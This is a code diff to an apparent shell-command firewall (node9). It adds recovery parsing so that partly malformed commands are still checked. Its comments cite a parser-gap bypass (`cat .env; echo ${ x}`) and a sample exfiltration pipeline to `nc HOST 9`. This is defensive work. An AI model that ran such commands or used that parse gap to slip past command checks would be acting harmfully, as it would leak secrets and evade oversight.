@@ -287,8 +287,191 @@ export function setExpansionLimit(command: string): void {
   expansionLimit = Math.max(MAX_EXPANDED_TEXT, 2 * command.length);
 }
 
+// ── A command the parser rejects (node9Firewall#518) ─────────────────────────
+// bash is more forgiving than the parser: it runs the statements before a bad
+// expansion and the lines after it, and it closes a heredoc at the end of the
+// text. A command the parser rejected used to be read by no gate at all, so
+// `cat .env; echo ${ x}` passed where `cat .env` is blocked. parseShared now
+// recovers: it closes an unclosed heredoc as bash does, and otherwise returns
+// a tree of the part that does parse, and records that the text was read
+// only in part (unreadSyntaxOf).
+
+/** Tries at a prefix cut before recovery gives up (the most a real command
+ *  needed was 11). */
+const MAX_PREFIX_ATTEMPTS = 16;
+/** Past this size only the heredoc repair is tried. */
+const MAX_RECOVERY_BYTES = 64 * 1024;
+/** Open heredocs one command is closed for. */
+const MAX_HEREDOC_REPAIRS = 4;
+
+/** Texts whose tree is only a part of them, with the parser's message. Kept
+ *  beside the tree cache, and dropped with its entry. */
+const partlyRead = new Map<string, string>();
+
+/**
+ * The parser's message when `command` could only be read in part, or null
+ * when it was read whole. For the text a shell is handed to run: the host
+ * asks about such a call (commands.unreadable). Other callers parse texts
+ * that may not be shell at all (a pattern, another language's code); a
+ * failure there says nothing about the call, so nothing is raised from the
+ * parse itself. (Raising it from every failed parse marked 65 of 2,500 real
+ * commands.)
+ */
+export function unreadSyntaxOf(command: string): string | null {
+  parseShared(command);
+  return partlyRead.get(command) ?? null;
+}
+
+function parserMessage(error: unknown): string {
+  // eslint-disable-next-line @typescript-eslint/no-explicit-any
+  const e = error as any;
+  return String(typeof e?.Error === 'function' ? e.Error() : (e?.message ?? e));
+}
+
+/** One parse outside the cache: the tree, or the parser's message. */
+// eslint-disable-next-line @typescript-eslint/no-explicit-any
+function parseOnce(text: string): { tree: any } | { error: string } {
+  try {
+    return { tree: toPlainTree(sharedParser().Parse(text, 'cmd')) };
+  } catch (error) {
+    const message = parserMessage(error);
+    // The parser stops reporting columns (`cmd:1:?:`) once it has read a line
+    // past 65,535 characters, for every later text too. A new parser gives
+    // the column back, unless this text is itself that long.
+    if (!/^cmd:\d+:\?:/.test(message)) return { error: message };
+    try {
+      return { tree: toPlainTree(getSyntax().NewParser().Parse(text, 'cmd')) };
+    } catch (again) {
+      return { error: parserMessage(again) };
+    }
+  }
+}
+
+/** The byte the parser's message points at in `text`, or null when it names
+ *  no column. */
+function byteOfError(message: string, text: string): number | null {
+  const at = /^cmd:(\d+):(\d+):/.exec(message);
+  if (!at) return null;
+  const lines = text.split('\n');
+  let start = 0;
+  for (let n = 0; n < Number(at[1]) - 1 && n < lines.length; n++)
+    start += Buffer.byteLength(lines[n], 'utf8') + 1;
+  return start + Number(at[2]) - 1;
+}
+
+const budgetOver = (): boolean => analysisDeadline !== null && Date.now() > analysisDeadline;
+
+/**
+ * The tree of a text the parser rejected, and the message when only a part
+ * of it could be read (`unread` null: read whole, through a heredoc repair).
+ */
+function recoverParse(
+  command: string,
+  firstError: string
+  // eslint-disable-next-line @typescript-eslint/no-explicit-any
+): { tree: any | typeof PARSE_FAIL; unread: string | null } {
+  // The message is shown to a person: one bounded line, no position prefix.
+  const unread = firstError
+    .replace(/^cmd:\d+:(?:\d+|\?):\s*/, '')
+    // It can quote a word of the command: printable ASCII only.
+    .replace(/[^\x20-\x7e]+/g, ' ')
+    .replace(/\s+/g, ' ')
+    .slice(0, 120);
+  const failed = { tree: PARSE_FAIL, unread };
+  const lines = command.split('\n');
+
+  // 1. An unclosed heredoc: bash takes the rest of the text as its body. Not
+  //    when a later line holds the delimiter text: bash and the parser could
+  //    then disagree on where the body ends, and this path asks no question.
+  let repaired = command;
+  let error = firstError;
+  for (let round = 0; round < MAX_HEREDOC_REPAIRS; round++) {
+    const m = /^cmd:(\d+):(?:\d+|\?): unclosed here-document '([^']*)'/.exec(error);
+    if (!m || m[2] === '') break;
+    if (lines.slice(Number(m[1])).some((line) => line.includes(m[2]))) break;
+    if (budgetOver()) return failed;
+    repaired += (repaired.endsWith('\n') ? '' : '\n') + m[2] + '\n';
+    const again = parseOnce(repaired);
+    if ('tree' in again) return { tree: again.tree, unread: null };
+    error = again.error;
+  }
+
+  const bytes = Buffer.from(command, 'utf8');
+  if (bytes.length > MAX_RECOVERY_BYTES) return failed;
+
+  // 2. The longest prefix that parses, cut at a statement boundary before the
+  //    error. Never after a backslash-newline: bash joins those two lines.
+  //    With no position the search starts at the end of the text, and with
+  //    no column at the end of the error's line: a cut past the error does
+  //    not parse, so the search only takes longer.
+  const at = /^cmd:(\d+):(\d+|\?):/.exec(firstError);
+  const errorLine = at ? Math.min(Number(at[1]), lines.length) : lines.length;
+  let lineStart = 0;
+  for (let n = 0; n < errorLine - 1; n++) lineStart += Buffer.byteLength(lines[n], 'utf8') + 1;
+  const errorByte = Math.min(
+    bytes.length,
+    at && at[2] !== '?'
+      ? lineStart + Number(at[2]) - 1
+      : lineStart + Buffer.byteLength(lines[errorLine - 1] ?? '', 'utf8')
+  );
+  let prefixEnd = 0;
+  for (let i = errorByte, attempts = 0; i > 0 && attempts < MAX_PREFIX_ATTEMPTS; i--) {
+    const ch = bytes[i - 1];
+    if (ch !== 0x0a && ch !== 0x3b && ch !== 0x26 && ch !== 0x7c) continue; // \n ; & |
+    let cut = i - 1;
+    while (cut > 0 && (bytes[cut - 1] === 0x26 || bytes[cut - 1] === 0x7c)) cut--; // && ||
+    i = cut + 1;
+    if (ch === 0x0a && cut > 0 && bytes[cut - 1] === 0x5c) continue; // backslash-newline
+    const candidate = bytes.subarray(0, cut).toString('utf8');
+    if (candidate.trim() === '') break;
+    if (budgetOver()) return failed;
+    attempts++;
+    const tried = parseOnce(candidate);
+    if ('tree' in tried) {
+      prefixEnd = cut;
+      break;
+    }
+    // The cut text fails earlier than its end (a quote or a heredoc body
+    // that opened lines above): go on from where the parser stopped, not
+    // one boundary at a time.
+    const earlier = byteOfError(tried.error, candidate);
+    if (earlier !== null && earlier < cut) i = earlier + 1;
+  }
+
+  // 3. The lines after the error line, when they parse by themselves: bash
+  //    goes on with the next line after a failed expansion.
+  let tailStart = bytes.length;
+  if (errorLine < lines.length) {
+    let start = 0;
+    for (let n = 0; n < errorLine; n++) start += Buffer.byteLength(lines[n], 'utf8') + 1;
+    const tail = bytes.subarray(start).toString('utf8');
+    if (tail.trim() !== '' && start >= prefixEnd && !budgetOver() && 'tree' in parseOnce(tail))
+      tailStart = start;
+  }
+  if (prefixEnd === 0 && tailStart === bytes.length) return failed;
+
+  // 4. One tree over the text with the unread span blanked, byte for byte and
+  //    with its newlines kept: every position in it is a position in the
+  //    command, so a caller that cuts the command by the tree still can.
+  const blank = Buffer.from(bytes);
+  for (let k = prefixEnd; k < tailStart; k++) if (blank[k] !== 0x0a) blank[k] = 0x20;
+  if (budgetOver()) return failed;
+  const whole = parseOnce(blank.toString('utf8'));
+  if ('tree' in whole) return { tree: whole.tree, unread };
+  // The two parts do not parse as one text: keep the prefix alone.
+  if (prefixEnd > 0) {
+    for (let k = tailStart; k < blank.length; k++) if (blank[k] !== 0x0a) blank[k] = 0x20;
+    const prefixOnly = parseOnce(blank.toString('utf8'));
+    if ('tree' in prefixOnly) return { tree: prefixOnly.tree, unread };
+  }
+  return failed;
+}
+
 // Exported for the sibling detectors (package-install.ts) so they share the
-// cache; the result is a read-only AST or the PARSE_FAIL symbol.
+// cache; the result is a read-only AST or the PARSE_FAIL symbol. A text the
+// parser rejects comes back as the tree of its readable part
+// (unreadSyntaxOf tells); a reader that needs the whole text or nothing takes
+// parseSharedWhole.
 
 // eslint-disable-next-line @typescript-eslint/no-explicit-any
 export function parseShared(command: string): any | typeof PARSE_FAIL {
@@ -311,17 +494,41 @@ export function parseShared(command: string): any | typeof PARSE_FAIL {
   // Typed loosely, as before: the probes below read `.Stmts[0]...` straight off it.
   // eslint-disable-next-line @typescript-eslint/no-explicit-any
   let parsed: any | typeof PARSE_FAIL;
-  try {
-    parsed = toPlainTree(sharedParser().Parse(command, 'cmd'));
-  } catch {
-    parsed = PARSE_FAIL;
+  let unread: string | null = null;
+  const first = parseOnce(command);
+  if ('tree' in first) parsed = first.tree;
+  else {
+    const recovered = recoverParse(command, first.error);
+    // A budget that ran out inside recovery is the budget's verdict, and the
+    // result is not kept: the next call starts with a budget of its own.
+    if (budgetOver()) {
+      analysisSpent = true;
+      return PARSE_FAIL;
+    }
+    parsed = recovered.tree;
+    unread = recovered.unread;
   }
   if (astCache.size >= AST_CACHE_MAX) {
     const oldest = astCache.keys().next().value;
-    if (oldest !== undefined) astCache.delete(oldest);
+    if (oldest !== undefined) {
+      astCache.delete(oldest);
+      partlyRead.delete(oldest);
+    }
   }
   astCache.set(command, parsed);
+  if (unread !== null) partlyRead.set(command, unread);
   return parsed;
+}
+
+/**
+ * parseShared for a reader that needs the whole text or nothing: a text read
+ * only in part is PARSE_FAIL here, and the reader takes the fallback it has
+ * for a text that does not parse (the raw text, a pattern, a question).
+ */
+// eslint-disable-next-line @typescript-eslint/no-explicit-any
+export function parseSharedWhole(command: string): any | typeof PARSE_FAIL {
+  const parsed = parseShared(command);
+  return partlyRead.has(command) ? PARSE_FAIL : parsed;
 }
 
 /**
@@ -334,9 +541,9 @@ export function parseShared(command: string): any | typeof PARSE_FAIL {
  */
 const EMPTY_EXTGLOB_RE = /([@?+*!])\(\)/g;
 export function parseableCommand(command: string): string {
-  if (!command.includes('()') || typeof parseShared(command) !== 'symbol') return command;
+  if (!command.includes('()') || typeof parseSharedWhole(command) !== 'symbol') return command;
   const respelt = command.replace(EMPTY_EXTGLOB_RE, '$1(|)');
-  return respelt !== command && typeof parseShared(respelt) !== 'symbol' ? respelt : command;
+  return respelt !== command && typeof parseSharedWhole(respelt) !== 'symbol' ? respelt : command;
 }
 
 /**
@@ -452,7 +659,9 @@ const accessViewCache = new Map<string, string>();
 
 function fileAccessViewImpl(command: string): string {
   const text = command.replace(INTERPRETER_LINE, '');
-  const f = parseShared(text);
+  // A text read only in part keeps all of its words: the rules that read
+  // this view are then the only readers of the part that did not parse.
+  const f = parseSharedWhole(text);
   if (f === PARSE_FAIL) return text;
   const toCharIndex = byteOffsetToCharIndex(text);
   const at = (byteOffset: number): number =>
@@ -582,6 +791,40 @@ export function nestedCommands(command: string): string[] {
   return [...out];
 }
 
+/** Shell texts one command is searched through for unread syntax. */
+const MAX_UNREAD_SCAN = 256;
+
+/**
+ * The parser's message when the command, or a text it hands a shell to run
+ * (`sh -c`, `eval`, a script on stdin, at any depth), could only be read in
+ * part (node9Firewall#518); null when all of it was read. A text for another
+ * tool (a pattern, another language's code) is not shell and is not looked
+ * at. Unlike nestedCommands no payload is dropped past a small count: a
+ * broken script placed after eight harmless ones is still found. A command
+ * that hands a shell more texts than the limit counts as not read. The texts
+ * are read as the shell is handed them (literalPayloadsOf, asRun): taken as
+ * written, `sh -c "echo \$(date)"` would be asked about on every use.
+ */
+export function unreadShellSyntax(command: string): string | null {
+  const seen = new Set<string>([command]);
+  let level = [command];
+  for (let depth = 0; depth <= MAX_UNWRAP_DEPTH && level.length > 0; depth++) {
+    const next: string[] = [];
+    for (const text of level) {
+      const message = unreadSyntaxOf(parseableCommand(text));
+      if (message !== null) return message;
+      for (const payload of literalPayloadsOf(text, 0, MAX_UNREAD_SCAN, true)) {
+        if (seen.has(payload)) continue;
+        if (seen.size > MAX_UNREAD_SCAN) return 'more shell texts than node9 reads in one command';
+        seen.add(payload);
+        next.push(payload);
+      }
+    }
+    level = next;
+  }
+  return null;
+}
+
 /** The text of each pipeline a command runs, in what it hands a shell too: a
  *  check that reads a pipe's stages as text would otherwise take the statement
  *  before it for the first stage (`npm run build; cat F | nc HOST 9`). */
@@ -648,7 +891,16 @@ export function functionCommands(command: string): string | null {
 }
 
 /** Every literal shell payload a command runs, one nesting level per call. */
-function literalPayloadsOf(command: string, depth: number): string[] {
+function literalPayloadsOf(
+  command: string,
+  depth: number,
+  limit = MAX_READING_PAYLOADS,
+  /** Read the words as the shell does: with the command's own variables, and
+   *  with a backslash inside double quotes taken off (`sh -c "echo \$(date)"`
+   *  hands the shell `echo $(date)`). The readings above take the words as
+   *  written. */
+  asRun = false
+): string[] {
   if (depth > 0) return [];
   const called = functionCommands(command);
   const out: string[] = called === null ? [] : [called];
@@ -660,8 +912,12 @@ function literalPayloadsOf(command: string, depth: number): string[] {
   const f = parseShared(command);
   if (f === PARSE_FAIL) return out;
   try {
-    walk(f, (node: unknown) => {
-      if (!node || out.length >= MAX_READING_PAYLOADS) return false;
+    const read = (visit: (node: unknown) => boolean): void => {
+      if (asRun) withAssignments(command, f, () => walk(f, visit));
+      else walk(f, visit);
+    };
+    read((node: unknown) => {
+      if (!node || out.length >= limit) return false;
       // eslint-disable-next-line @typescript-eslint/no-explicit-any
       const n = node as any;
       readStdinScripts(n, (code) => {
@@ -960,7 +1216,8 @@ function interpreterHeredocSpans(f: any, at: (byte: number) => number): Array<[n
 }
 
 function normalizeCommandForPolicyImpl(command: string, codeBodies: boolean): CommandReadings {
-  const f = parseShared(command);
+  // The text rules read the whole text or the raw text, never a part.
+  const f = parseSharedWhole(command);
   // fail open for FPs, not FNs — every reading falls back to the raw text
   if (f === PARSE_FAIL)
     return { posix: command, separator: command, folded: command, boundary: command };
@@ -3500,7 +3757,7 @@ let payloadNesting = 0;
  */
 function shellPayloadNeedsReview(payload: string): boolean {
   if (payloadNesting >= MAX_PAYLOAD_NESTING) return true;
-  const f = parseShared(payload);
+  const f = parseSharedWhole(payload);
   if (f === PARSE_FAIL) return true;
   let review = false;
   payloadNesting++;
@@ -3549,7 +3806,7 @@ const MAX_INLINE_CALLS = 16;
 
 /** Every statement in a command that runs inline code, or PARSE_FAIL. */
 function inlineExecCalls(command: string, depth = 0): InlineCall[] | typeof PARSE_FAIL {
-  const f = parseShared(command);
+  const f = parseSharedWhole(command);
   if (f === PARSE_FAIL) return PARSE_FAIL;
   const calls: InlineCall[] = [];
   try {
@@ -4818,9 +5075,12 @@ export function walkCommandScope(
 export function withCommandScope(
   command: string,
   // eslint-disable-next-line @typescript-eslint/no-explicit-any
-  body: (file: any, enter: (stmt: any) => void) => void
+  body: (file: any, enter: (stmt: any) => void) => void,
+  /** The reader has a reading of its own for a text that does not parse, over
+   *  the whole text: a text read only in part is 'parse-fail' for it. */
+  whole = false
 ): 'ok' | 'parse-fail' {
-  const f = parseShared(command);
+  const f = whole ? parseSharedWhole(command) : parseShared(command);
   if (f === PARSE_FAIL) return 'parse-fail';
   withAssignments(command, f, () => body(f, trackStatement));
   return 'ok';
@@ -8784,7 +9044,7 @@ export function analyzeShellCommand(command: string): ShellCommandAnalysis {
 
   try {
     // One parse per command (fw#410); a failed parse takes the regex fallback below.
-    const f = parseShared(command);
+    const f = parseSharedWhole(command);
     if (f === PARSE_FAIL) throw new Error('parse failed');
     walk(f, (node: unknown) => {
       if (!node) return false;
